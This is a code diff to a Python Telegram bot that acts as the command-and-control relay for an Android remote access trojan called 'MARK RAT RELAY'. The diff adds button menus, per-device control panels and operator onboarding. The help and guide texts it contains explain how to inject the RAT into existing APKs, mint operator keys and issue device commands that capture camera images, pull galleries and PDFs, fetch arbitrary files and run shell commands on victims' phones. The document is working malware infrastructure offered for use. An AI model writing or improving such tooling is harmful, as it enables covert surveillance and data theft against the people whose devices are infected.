@@ -511,16 +511,19 @@ def tg_api(method: str, payload=None, body: bytes = None, content_type: str = No
         return {"ok": False, "error_code": 502, "description": str(error)[:300]}
 
 
-def tg_send_message(chat_id: int, text: str, retries: int = 3) -> dict:
+def tg_send_message(chat_id: int, text: str, retries: int = 3, reply_markup=None) -> dict:
     if not text:
         text = "(empty)"
     last = {"ok": False, "description": "not sent"}
     for attempt in range(retries):
-        last = tg_api("sendMessage", {
+        payload = {
             "chat_id": chat_id,
             "text": text[:MAX_TEXT_CHARS],
             "disable_web_page_preview": True,
-        })
+        }
+        if reply_markup is not None:
+            payload["reply_markup"] = reply_markup
+        last = tg_api("sendMessage", payload)
         if last.get("ok"):
             return last
         code = last.get("error_code", 0)
@@ -532,6 +535,31 @@ def tg_send_message(chat_id: int, text: str, retries: int = 3) -> dict:
         else:
             break
     return last
+
+
+def tg_edit_message(chat_id: int, message_id, text: str, reply_markup=None) -> dict:
+    if not message_id:
+        return tg_send_message(chat_id, text, reply_markup=reply_markup)
+    payload = {
+        "chat_id": chat_id,
+        "message_id": message_id,
+        "text": text[:MAX_TEXT_CHARS],
+        "disable_web_page_preview": True,
+    }
+    if reply_markup is not None:
+        payload["reply_markup"] = reply_markup
+    result = tg_api("editMessageText", payload)
+    if not result.get("ok") and "not modified" in str(result.get("description", "")).lower():
+        return {"ok": True}
+    return result
+
+
+def tg_answer_callback(callback_id: str, text: str = "", show_alert: bool = False) -> dict:
+    return tg_api("answerCallbackQuery", {
+        "callback_query_id": callback_id,
+        "text": (text or "")[:200],
+        "show_alert": bool(show_alert),
+    }, timeout=15.0)
 
 
 def sanitize_filename(name: str) -> str:
@@ -575,25 +603,32 @@ def tg_send_file(chat_id: int, filename: str, mime: str, data: bytes, caption: s
 # --------------------------------------------------------------------------
 
 HELP_TEXT = (
-    "RAT relay control\n"
-    "/newkey <label> - mint a RAT-... license key (data goes to you)\n"
-    "/ls - list your keys/devices and online state\n"
-    "/code <key|id|label> - resend client + inject code for a key\n"
-    "/unbind <key|id|label> - clear the HWID/installation binding\n"
-    "/revoke <key|id|label> - block a key\n"
-    "/info - full guide: API, code snippets, hosting, commands\n"
-    "/myid - show your chat id and role\n"
-    "/status - server uptime, URL, online devices\n"
-    "/help - this menu\n"
+    "⚡️ MARK RAT RELAY — CONTROL PANEL ⚡️\n"
+    "━━━━━━━━━━━━━━━━━━━━━━━\n"
+    "🔑 /newkey <label> — mint a RAT-... license key (data goes to you)\n"
+    "📱 /ls — keys & devices with online state\n"
+    "🧾 /code <key|id|label> — resend client + inject code for a key\n"
+    "🔓 /unbind <key|id|label> — clear the HWID/installation binding\n"
+    "⛔️ /revoke <key|id|label> — block a key\n"
+    "📖 /info — full guide: API, code snippets, hosting, commands\n"
+    "🆔 /myid — show your chat id and role\n"
+    "📊 /status — uptime, URL, online devices\n"
+    "❓ /help — this menu\n"
+    "🏠 /menu — tap-button control panel\n"
     "\n"
-    "Owner only: /addadmin <chat_id> [name], /deladmin <chat_id>, /admins,\n"
-    "/assign <key|id|label> <chat_id>\n"
+    "👑 OWNER ONLY\n"
+    "➕ /addadmin <chat_id> [name]\n"
+    "➖ /deladmin <chat_id>\n"
+    "👥 /admins\n"
+    "🔀 /assign <key|id|label> <chat_id>\n"
     "\n"
-    "Client SDK: SteroidAuthClient.connect(key) then client.send(\"data\").\n"
-    "Device commands: send plain /cam /gallery /pdf /get /shell /info /ping /grant\n"
-    "to broadcast to your devices, or prefix with the 4+ char key id:\n"
-    "  ab12cd34: /cam front\n"
-    "Replies from each device arrive prefixed with its label."
+    "☕️ Client SDK: SteroidAuthClient.connect(key) then client.send(\"data\").\n"
+    "📡 Device commands — tap a device in /ls, or send plain:\n"
+    "   /ping /info /grant /cam [front|back] /gallery [n] [offset]\n"
+    "   /pdf [n] [offset] /get <path> /shell <cmd> /help\n"
+    "🎯 Target one device by prefixing its 4+ char key id:\n"
+    "   ab12cd34: /cam front\n"
+    "📬 Replies from each device arrive prefixed with its label."
 )
 
 
@@ -619,10 +654,12 @@ def split_text(text: str, limit: int = MAX_TEXT_CHARS):
     return chunks
 
 
-def send_long(chat_id: int, text: str) -> bool:
+def send_long(chat_id: int, text: str, reply_markup=None) -> bool:
+    chunks = split_text(text)
     ok = True
-    for chunk in split_text(text):
-        result = tg_send_message(chat_id, chunk)
+    for index, chunk in enumerate(chunks):
+        markup = reply_markup if index == len(chunks) - 1 else None
+        result = tg_send_message(chat_id, chunk, reply_markup=markup)
         ok = ok and bool(result.get("ok"))
     return ok
 
@@ -737,12 +774,12 @@ def guide_text(chat_id: int) -> str:
     role = "owner" if is_owner else ("admin" if is_admin_chat(chat_id) else "guest")
     url = PUBLIC_URL or "(PUBLIC_URL not set)"
     lines = [
-        "RAT relay - full guide",
-        f"role: {role} ({admin_display(chat_id)}) | chat id: {chat_id}",
-        f"bot: @ratrp_bot | relay: {url}",
-        f"app: {APP_NAME} / {APP_ID} | session TTL: {SESSION_TTL_SECONDS // 60} min",
+        "⚡️ MARK RAT RELAY — FULL GUIDE ⚡️",
+        f"🪪 role: {role} ({admin_display(chat_id)}) | chat id: {chat_id}",
+        f"🤖 bot: @ratrp_bot | 🌐 relay: {url}",
+        f"🧩 app: {APP_NAME} / {APP_ID} | ⏳ session TTL: {SESSION_TTL_SECONDS // 60} min",
         "",
-        "HOW ACCESS WORKS",
+        "🔐 HOW ACCESS WORKS",
         "1. Any new user messages the bot and gets their numeric chat id.",
         "2. Owner runs /addadmin <chat_id> <name> to make them admin.",
         "3. An admin runs /newkey <label>, gets a RAT-... key + client/inject code.",
@@ -750,7 +787,7 @@ def guide_text(chat_id: int) -> str:
         "5. Everything the APK/client sends arrives in the key owner's chat as [label] ...",
         "6. Owner sees/manages all keys; admin only sees/controls own keys.",
         "",
-        "COMMANDS (everyone authorized)",
+        "🎛 COMMANDS (everyone authorized)",
         "/newkey <label> - mint key owned by you + full code block",
         "/ls - keys/devices with online state, HWID, owner (owner sees all)",
         "/code <key|id|label> - resend code block for a key",
@@ -762,7 +799,7 @@ def guide_text(chat_id: int) -> str:
     if is_owner:
         lines += [
             "",
-            "OWNER ONLY",
+            "👑 OWNER ONLY",
             "/addadmin <chat_id> [name] - authorize an admin",
             "/deladmin <chat_id> - remove admin (their keys move back to you)",
             "/admins - list owner + admins with key counts",
@@ -770,7 +807,7 @@ def guide_text(chat_id: int) -> str:
         ]
     lines += [
         "",
-        "CLIENT JAVA (SteroidAuthClient; needs INTERNET; call off main thread)",
+        "☕️ CLIENT JAVA (SteroidAuthClient; needs INTERNET; call off main thread)",
         f'new SteroidAuthClient("{APP_NAME}", "{APP_OWNER_ID}", "{APP_SECRET}", "{APP_VERSION}", "{url}")',
         '    .setLabel("myapp")',
         '    .connect("RAT-XXXX-XXXX-XXXX-XXXX");',
@@ -781,7 +818,7 @@ def guide_text(chat_id: int) -> str:
         "(403 INSTALLATION_MISMATCH -> /unbind); heartbeat auto-renews every 30s.",
         "Build client dex: powershell -File .\\build.ps1 -ClientOnly",
         "",
-        "CLIENT HTTP API (/api/v1/client/...)",
+        "🌐 CLIENT HTTP API (/api/v1/client/...)",
         "POST init {name,ownerId,secret,version} -> applicationId",
         "POST license/activate {licenseKey,installationId?,label?,deviceName?} -> sessionToken",
         "POST session/check {} + Authorization: Bearer <token>",
@@ -790,23 +827,23 @@ def guide_text(chat_id: int) -> str:
         "GET  poll?offset=&timeout= + Bearer -> {updates:[{update_id,text}]}",
         "Legacy payload routes: /api/poll, /api/sendMessage, /api/sendFile + X-Rat-Key.",
         "",
-        "INJECT EXISTING APK",
+        "💉 INJECT EXISTING APK",
         f'powershell -File .\\inject.ps1 -HostApk <apk> -RelayUrl "{url}" -LicenseKey "<key>" -DeviceLabel "<label>"',
         f'sh inject.sh --host host.apk --relay "{url}" --key "<key>" --label "<label>"',
         "Payload: root-only Android RAT (com.ollie.rat), Telegram controlled.",
         "",
-        "DEVICE COMMANDS (send as plain message; prefix id: e.g. ab12cd34: /cam front)",
+        "📡 DEVICE COMMANDS (tap a device in /ls, or send plain; prefix id e.g. ab12cd34: /cam front)",
         "/ping /info /grant /cam [back|front] /gallery [count] [offset]",
         "/pdf [count] [offset] /get <absolute path> /shell <cmd> /help /start",
         "Owner broadcast hits all devices; admin broadcast hits own devices only.",
         "",
-        "HOSTING / KEEPING ALIVE",
-        "- Local PC: server + cloudflared + watchdog (server/watchdog.ps1).",
-        "- Watchdog restarts dead relay/tunnel and Telegram-notifies if URL changes.",
-        "- Permanent URL: Render free web service from render.yaml (python server/app.py).",
-        "- Render env: BOT_TOKEN, KEY_SECRET, OWNER_CHAT_ID, APP_SECRET; free disk is",
-        "  ephemeral (keys are stateless HMAC so they survive; bindings/revokes reset).",
-        "- Only ONE Telegram poller per bot token: stop local tunnel before Render.",
+        "🛰 HOSTING / KEEPING ALIVE",
+        "- Live relay: Render web service mark-relay (python app.py).",
+        "- Self-ping every 5 min to <PUBLIC_URL>/healthz keeps the free instance awake.",
+        "- GitHub Actions keepawake.yml + keepalive.yml also curl /healthz every 5 min.",
+        "- GET and HEAD /healthz both return 200 for UptimeRobot / external monitors.",
+        "- Only ONE Telegram poller per bot token: never run a local relay alongside Render.",
+        "- Keys are stateless HMAC; admins/bindings/state pinned to Telegram survive restarts.",
         "- /newkey and /info always print the current PUBLIC_URL.",
     ]
     return "\n".join(lines)
@@ -870,6 +907,200 @@ def device_lines(chat_id=None, owner_view: bool = True):
     return lines
 
 
+REPLY_MENU_MAP = {
+    "🔑 New Key": "/newkey device",
+    "📱 Devices": "/ls",
+    "📊 Status": "/status",
+    "🆔 My ID": "/myid",
+    "📖 Guide": "/info",
+    "👑 Admins": "/admins",
+    "❓ Help": "/help",
+}
+
+
+def reply_menu_keyboard(owner_view: bool):
+    rows = [
+        ["🔑 New Key", "📱 Devices"],
+        ["📊 Status", "🆔 My ID"],
+        ["📖 Guide", "❓ Help"],
+    ]
+    if owner_view:
+        rows.append(["👑 Admins"])
+    return {
+        "keyboard": rows,
+        "resize_keyboard": True,
+        "is_persistent": True,
+        "input_field_placeholder": "Pick an action or type a command…",
+    }
+
+
+def inline_menu_keyboard(owner_view: bool):
+    rows = [
+        [{"text": "🔑 New Key", "callback_data": "m:newkey"}, {"text": "📱 Devices", "callback_data": "m:ls"}],
+        [{"text": "📊 Status", "callback_data": "m:status"}, {"text": "🆔 My ID", "callback_data": "m:myid"}],
+        [{"text": "📖 Guide", "callback_data": "m:info"}, {"text": "❓ Help", "callback_data": "m:help"}],
+    ]
+    if owner_view:
+        rows.append([{"text": "👑 Admins", "callback_data": "m:admins"}])
+    return {"inline_keyboard": rows}
+
+
+def device_actions_keyboard(kid: str):
+    return {"inline_keyboard": [
+        [
+            {"text": "⚡️ Ping", "callback_data": f"d:{kid}:ping"},
+            {"text": "📍 Info", "callback_data": f"d:{kid}:info"},
+            {"text": "🔐 Grant", "callback_data": f"d:{kid}:grant"},
+        ],
+        [
+            {"text": "📷 Cam Front", "callback_data": f"d:{kid}:cam front"},
+            {"text": "📸 Cam Back", "callback_data": f"d:{kid}:cam back"},
+        ],
+        [
+            {"text": "🖼 Gallery 6", "callback_data": f"d:{kid}:gallery 6"},
+            {"text": "📄 PDF 5", "callback_data": f"d:{kid}:pdf 5"},
+        ],
+        [
+            {"text": "💻 Shell help", "callback_data": f"d:{kid}:shellhelp"},
+            {"text": "📂 Get help", "callback_data": f"d:{kid}:gethelp"},
+        ],
+        [
+            {"text": "📱 Devices", "callback_data": "m:ls"},
+            {"text": "🏠 Menu", "callback_data": "m:menu"},
+        ],
+    ]}
+
+
+def devices_inline_keyboard(chat_id, owner_view: bool):
+    now = time.time()
+    rows = []
+    for kid in known_kids():
+        if not owner_view and key_owner_chat(kid) != int(chat_id):
+            continue
+        dev = get_device(kid)
+        online = bool(dev.last_seen and now - dev.last_seen < ONLINE_WINDOW_SECONDS)
+        dot = "🟢" if online else "⚪️"
+        label = dev.label or "device"
+        rows.append([{"text": f"{dot} {label} · {kid}", "callback_data": f"d:{kid}:menu"}])
+    rows.append([
+        {"text": "🔄 Refresh", "callback_data": "m:ls"},
+        {"text": "🏠 Menu", "callback_data": "m:menu"},
+    ])
+    return {"inline_keyboard": rows}
+
+
+def newkey_inline_keyboard():
+    return {"inline_keyboard": [
+        [{"text": "📱 Devices", "callback_data": "m:ls"}, {"text": "📊 Status", "callback_data": "m:status"}],
+        [{"text": "📖 Guide", "callback_data": "m:info"}, {"text": "🏠 Menu", "callback_data": "m:menu"}],
+    ]}
+
+
+def menu_text(owner_view: bool) -> str:
+    lines = [
+        "🏠 MARK RAT RELAY — MAIN MENU",
+        "━━━━━━━━━━━━━━━━━━━━━━━",
+        "🔑 New Key — mint a RAT key + full inject code",
+        "📱 Devices — device list, tap one for controls",
+        "📊 Status — uptime, relay URL, online count",
+        "🆔 My ID — your chat id and role",
+        "📖 Guide — setup, client API, device commands",
+        "❓ Help — command cheat sheet",
+    ]
+    if owner_view:
+        lines.append("👑 Admins — owner-only admin list")
+    lines.append("")
+    lines.append("👇 Tap a button below, or use the keyboard at the bottom.")
+    return "\n".join(lines)
+
+
+def send_main_menu(chat_id: int, owner_view: bool, edit_message_id=None) -> None:
+    text = menu_text(owner_view)
+    markup = inline_menu_keyboard(owner_view)
+    if edit_message_id:
+        result = tg_edit_message(chat_id, edit_message_id, text, reply_markup=markup)
+        if result.get("ok"):
+            return
+    tg_send_message(chat_id, text, reply_markup=markup)
+
+
+def handle_callback_query(callback_id: str, chat_id: int, data: str, message_id=None) -> None:
+    chat_id = int(chat_id)
+    if not is_admin_chat(chat_id):
+        tg_answer_callback(callback_id, "🚫 not authorized — ask owner: /addadmin <your id>", show_alert=True)
+        return
+    owner_view = is_owner_chat(chat_id)
+    data = data or ""
+
+    if data.startswith("m:"):
+        action = data[2:]
+        if action == "newkey":
+            tg_answer_callback(callback_id, "🔑 minting a fresh key…")
+            handle_chat_message(chat_id, "/newkey device")
+            return
+        if action == "menu":
+            tg_answer_callback(callback_id, "🏠 main menu")
+            send_main_menu(chat_id, owner_view, edit_message_id=message_id)
+            return
+        mapping = {
+            "ls": "/ls",
+            "status": "/status",
+            "info": "/info",
+            "help": "/help",
+            "myid": "/myid",
+            "admins": "/admins",
+        }
+        command = mapping.get(action)
+        if command:
+            tg_answer_callback(callback_id, "⏳ loading…")
+            handle_chat_message(chat_id, command)
+            return
+        tg_answer_callback(callback_id, "unknown menu action")
+        return
+
+    if data.startswith("d:"):
+        parts = data.split(":", 2)
+        if len(parts) != 3:
+            tg_answer_callback(callback_id, "bad button data", show_alert=True)
+            return
+        kid_arg, action = parts[1], parts[2]
+        dev = resolve_device_arg(kid_arg)
+        if dev is None:
+            tg_answer_callback(callback_id, "device not found — /ls", show_alert=True)
+            return
+        if not can_manage_key(chat_id, dev.kid):
+            tg_answer_callback(callback_id, "🚫 that device belongs to another admin", show_alert=True)
+            return
+        label = dev.label or dev.kid
+        if action == "menu":
+            tg_answer_callback(callback_id, f"⚙️ {label} controls")
+            text = (
+                f"⚙️ DEVICE CONTROLS — {label}\n"
+                f"━━━━━━━━━━━━━━━━━━━━━━━\n"
+                f"🆔 id: {dev.kid}\n"
+                f"🔑 key: {dev.key or '(unknown)'}\n"
+                f"📱 model: {dev.device or '(not reported yet)'}\n"
+                f"👇 Tap an action below. For /shell and /get, send text with id prefix."
+            )
+            if message_id:
+                result = tg_edit_message(chat_id, message_id, text, reply_markup=device_actions_keyboard(dev.kid))
+                if result.get("ok"):
+                    return
+            tg_send_message(chat_id, text, reply_markup=device_actions_keyboard(dev.kid))
+            return
+        if action in ("shellhelp", "gethelp"):
+            hint = f"{dev.kid}: /shell <command>" if action == "shellhelp" else f"{dev.kid}: /get <absolute path>"
+            tg_answer_callback(callback_id, f"✍️ send: {hint}", show_alert=True)
+            return
+        command = "/" + action.strip()
+        enqueue_command(dev, command)
+        tg_answer_callback(callback_id, f"📡 sent {command} → {label}")
+        tg_send_message(chat_id, f"📡 -> {label} {command}", reply_markup=device_actions_keyboard(dev.kid))
+        return
+
+    tg_answer_callback(callback_id, "unknown button")
+
+
 def handle_device_command(chat_id: int, text: str, owner_view: bool) -> None:
     match = re.match(r"^([A-Za-z0-9]{4,8})\s*[:> ]\s*(/.*)$", text, re.S)
     if match:
@@ -907,6 +1138,7 @@ def handle_chat_message(chat_id: int, text: str, chat_type: str = "private") -> 
     text = (text or "").strip()
     if not text:
         return
+    text = REPLY_MENU_MAP.get(text, text)
 
     if STATE.owner_chat_id is None:
         if text == "/start" or text.startswith("/start "):
@@ -918,7 +1150,8 @@ def handle_chat_message(chat_id: int, text: str, chat_type: str = "private") -> 
                     STATE.owner_chat_id = chat_id
                     STATE.save()
             print(f"[owner] bound chat id {chat_id} via /start")
-            send_long(chat_id, "owner bound.\n\n" + guide_text(chat_id))
+            send_long(chat_id, "👑 owner bound.\n\n" + guide_text(chat_id), reply_markup=reply_menu_keyboard(True))
+            send_main_menu(chat_id, True)
             return
         if text.startswith("/bind"):
             parts = text.split(None, 1)
@@ -928,7 +1161,8 @@ def handle_chat_message(chat_id: int, text: str, chat_type: str = "private") -> 
                         STATE.owner_chat_id = chat_id
                         STATE.save()
                 print(f"[owner] bound chat id {chat_id} via /bind")
-                send_long(chat_id, "owner bound.\n\n" + guide_text(chat_id))
+                send_long(chat_id, "👑 owner bound.\n\n" + guide_text(chat_id), reply_markup=reply_menu_keyboard(True))
+                send_main_menu(chat_id, True)
             else:
                 tg_send_message(chat_id, "bad or missing bind code")
             return
@@ -945,14 +1179,16 @@ def handle_chat_message(chat_id: int, text: str, chat_type: str = "private") -> 
     command = token.split("@", 1)[0].lower()
     rest = text[len(token):].strip()
 
-    if command == "/help":
-        send_long(chat_id, HELP_TEXT)
+    if command in ("/help", "/menu"):
+        send_long(chat_id, HELP_TEXT, reply_markup=reply_menu_keyboard(owner_view))
+        send_main_menu(chat_id, owner_view)
     elif command == "/start":
-        send_long(chat_id, guide_text(chat_id))
+        send_long(chat_id, guide_text(chat_id), reply_markup=reply_menu_keyboard(owner_view))
+        send_main_menu(chat_id, owner_view)
     elif command in ("/info", "/guide"):
         send_long(chat_id, guide_text(chat_id))
     elif command in ("/myid", "/whoami"):
-        tg_send_message(chat_id, f"chat id: {chat_id}\nrole: {'owner' if owner_view else 'admin'} ({admin_display(chat_id)})")
+        tg_send_message(chat_id, f"🆔 chat id: {chat_id}\n🪪 role: {'👑 owner' if owner_view else '🛡 admin'} ({admin_display(chat_id)})")
     elif command == "/status":
         with STATE.lock:
             total_keys = len(STATE.keys)
@@ -961,13 +1197,16 @@ def handle_chat_message(chat_id: int, text: str, chat_type: str = "private") -> 
         devices = [get_device(kid) for kid in known_kids()]
         online = sum(1 for dev in devices if dev.last_seen and time.time() - dev.last_seen < ONLINE_WINDOW_SECONDS)
         lines = [
-            f"relay: {PUBLIC_URL or '(PUBLIC_URL not set)'}",
-            f"app: {APP_NAME} / {APP_ID}",
-            f"uptime: {int(time.time() - STARTED_AT)}s | keys: {total_keys} | admins: {admins} | revoked: {revoked}",
-            f"devices: {len(devices)} known, {online} online (45s window)",
-            f"session TTL: {SESSION_TTL_SECONDS // 60} min | poller: running",
+            "📊 RELAY STATUS",
+            "━━━━━━━━━━━━━━━━━━━━━━━",
+            f"🌐 relay: {PUBLIC_URL or '(PUBLIC_URL not set)'}",
+            f"🧩 app: {APP_NAME} / {APP_ID}",
+            f"⏱ uptime: {int(time.time() - STARTED_AT)}s",
+            f"🔑 keys: {total_keys} | 👥 admins: {admins} | ⛔️ revoked: {revoked}",
+            f"📱 devices: {len(devices)} known, 🟢 {online} online (45s window)",
+            f"⏳ session TTL: {SESSION_TTL_SECONDS // 60} min | 📡 poller: running",
         ]
-        tg_send_message(chat_id, "\n".join(lines))
+        send_long(chat_id, "\n".join(lines), reply_markup=inline_menu_keyboard(owner_view))
     elif command == "/newkey":
         label = sanitize_label(rest or "device")
         key = make_key()
@@ -987,9 +1226,9 @@ def handle_chat_message(chat_id: int, text: str, chat_type: str = "private") -> 
         with dev.cond:
             dev.key = key
             dev.label = label
-        body = "\n".join(integration_lines(kid, key, label))
-        body += f"\n\nEvery message/file from this key arrives in your chat ({chat_id})."
-        send_long(chat_id, body)
+        body = "🔑 NEW KEY MINTED\n━━━━━━━━━━━━━━━━━━━━━━━\n" + "\n".join(integration_lines(kid, key, label))
+        body += f"\n\n📬 Every message/file from this key arrives in your chat ({chat_id})."
+        send_long(chat_id, body, reply_markup=newkey_inline_keyboard())
     elif command == "/code":
         if not rest:
             tg_send_message(chat_id, "usage: /code <key|id|label>")
@@ -1009,7 +1248,11 @@ def handle_chat_message(chat_id: int, text: str, chat_type: str = "private") -> 
         send_long(chat_id, "\n".join(integration_lines(kid, info.get("key", ""), info.get("label", "device"))))
     elif command in ("/ls", "/keys", "/devices"):
         lines = device_lines(chat_id, owner_view)
-        send_long(chat_id, "\n".join(lines) if lines else "no keys yet. /newkey <label>")
+        if lines:
+            body = "📱 DEVICES & KEYS\n━━━━━━━━━━━━━━━━━━━━━━━\n" + "\n".join(lines)
+        else:
+            body = "📭 no keys yet — tap 🔑 New Key or use /newkey <label>"
+        send_long(chat_id, body, reply_markup=devices_inline_keyboard(chat_id, owner_view))
     elif command == "/unbind":
         if not rest:
             tg_send_message(chat_id, "usage: /unbind <key|id|label>")
@@ -1073,16 +1316,17 @@ def handle_chat_message(chat_id: int, text: str, chat_type: str = "private") -> 
         print(f"[admin] added {target_id} ({name})")
         tg_send_message(chat_id, f"admin {'updated' if existing else 'added'}: {target_id} ({name})")
         welcome = (
-            f"you are now admin '{name}' on @ratrp_bot.\n"
-            f"chat id: {target_id}\n\n"
-            "Start here:\n"
-            "/newkey <label> - mint your own RAT-... key + full code\n"
-            "/ls - your keys/devices\n"
-            "/info - complete guide (client code, inject, API, device commands)\n"
-            "/help - command list\n\n"
-            "Anything an APK/client using your key sends arrives in this chat."
+            f"🎉 you are now admin '{name}' on @ratrp_bot.\n"
+            f"🆔 chat id: {target_id}\n\n"
+            "🚀 Start here:\n"
+            "🔑 /newkey <label> - mint your own RAT-... key + full code\n"
+            "📱 /ls - your keys/devices\n"
+            "📖 /info - complete guide (client code, inject, API, device commands)\n"
+            "🏠 /menu - tap-button control panel\n"
+            "❓ /help - command list\n\n"
+            "📬 Anything an APK/client using your key sends arrives in this chat."
         )
-        tg_send_message(target_id, welcome)
+        tg_send_message(target_id, welcome, reply_markup=reply_menu_keyboard(False))
     elif command == "/deladmin":
         if not owner_view:
             tg_send_message(chat_id, "owner only.")
@@ -1182,7 +1426,7 @@ def telegram_loop() -> None:
             response = tg_api("getUpdates", {
                 "offset": STATE.tg_offset,
                 "timeout": 25,
-                "allowed_updates": ["message"],
+                "allowed_updates": ["message", "callback_query"],
             }, timeout=40.0)
             if not response.get("ok"):
                 raise RuntimeError(response.get("description", "getUpdates failed"))
@@ -1196,6 +1440,21 @@ def telegram_loop() -> None:
                 if update_id >= STATE.tg_offset:
                     STATE.tg_offset = update_id + 1
                     changed = True
+                callback = update.get("callback_query")
+                if callback:
+                    try:
+                        cb_id = callback.get("id")
+                        cb_data = callback.get("data") or ""
+                        cb_message = callback.get("message") or {}
+                        cb_chat = cb_message.get("chat") or {}
+                        cb_chat_id = cb_chat.get("id")
+                        cb_chat_type = cb_chat.get("type") or "private"
+                        cb_message_id = cb_message.get("message_id")
+                        if cb_id and cb_chat_id is not None and cb_chat_type == "private":
+                            handle_callback_query(cb_id, int(cb_chat_id), cb_data, cb_message_id)
+                    except Exception as error:  # keep the poller alive
+                        print(f"[owner] callback error: {error}")
+                    continue
                 message = update.get("message") or {}
                 chat = message.get("chat") or {}
                 sender = message.get("from") or {}
